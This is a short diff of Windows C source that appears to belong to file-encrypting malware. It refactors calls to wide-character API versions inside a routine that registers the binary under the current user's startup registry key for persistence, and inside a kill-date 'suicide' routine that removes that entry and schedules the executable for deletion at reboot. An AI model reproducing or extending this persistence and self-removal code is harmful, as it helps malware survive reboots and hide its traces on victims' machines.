@@ -1,7 +1,8 @@
+
 #include <Windows.h>
 #include "config.h"
 #include "logging.h"
-
+#include "utils.h"
 
 /* Encrypt a given file */
 // We probably need to dealloc 'lpLogFilePath'...
@@ -37,9 +38,7 @@ void RegisterToRunAtStartup()
 
 	WCHAR wcCurrentPath[MAX_PATH] = { 0 };
 	HKEY regKey = NULL;
-	
-	// Get instance's path
-	GetModuleFileName(NULL, wcCurrentPath, MAX_PATH);
+	GetModuleFileNameW(NULL, wcCurrentPath, MAX_PATH);
 	
 	// Open Handle to the registry key
 	if (RegOpenKeyExW(HKEY_CURRENT_USER, REGISTRY_STARTUP_PATH, 0, KEY_WRITE, &regKey) == ERROR_SUCCESS)
@@ -68,7 +67,7 @@ BOOL CheckAndSuicideIfNeeded()
 		DebugMessage(L"Suicide date passed. SUICDING NOW!");
 
 		// Get instance's path
-		GetModuleFileName(NULL, wcCurrentPath, MAX_PATH);
+		GetModuleFileNameW(NULL, wcCurrentPath, MAX_PATH);
 
 		// Remove from registry
 		if (RegOpenKeyW(HKEY_CURRENT_USER, REGISTRY_STARTUP_PATH, &regKey) == ERROR_SUCCESS)
@@ -78,7 +77,7 @@ BOOL CheckAndSuicideIfNeeded()
 		}
 		
 		// Set for later deletion (reboot)
-		MoveFileEx(wcCurrentPath, NULL, MOVEFILE_DELAY_UNTIL_REBOOT);
+		MoveFileExW(wcCurrentPath, NULL, MOVEFILE_DELAY_UNTIL_REBOOT);
 		return TRUE;
 	}
 	DebugMessage(L"Not suiciding today..");
